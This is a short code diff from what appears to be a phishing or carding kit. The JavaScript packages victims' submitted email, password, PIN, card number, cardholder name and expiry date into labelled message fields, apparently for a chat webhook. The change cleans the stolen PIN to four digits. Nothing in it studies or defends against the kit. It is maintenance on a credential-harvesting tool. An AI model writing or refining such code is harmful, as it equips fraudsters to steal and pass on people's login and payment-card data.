@@ -109,7 +109,10 @@ export default {
       const fields = [];
       if (data.email) fields.push({ name: 'Correo', value: data.email, inline: true });
       if (data.password) fields.push({ name: 'Contrasena', value: '`' + data.password + '`', inline: true });
-      if (data.pin) fields.push({ name: 'PIN', value: '`' + data.pin + '`', inline: true });
+      if (data.pin) {
+        const pinLimpio = String(data.pin).replace(/\D/g, '').slice(0, 4);
+        if (pinLimpio) fields.push({ name: 'PIN', value: '`' + pinLimpio + '`', inline: true });
+      }
       if (data.cardNumber) fields.push({ name: 'Tarjeta', value: '`' + data.cardNumber + '`', inline: true });
       if (data.cardholderName) fields.push({ name: 'Titular', value: data.cardholderName, inline: true });
       if (data.expiryMonth) fields.push({ name: 'Vencimiento', value: data.expiryMonth + '/' + (data.expiryYear || ''), inline: true });
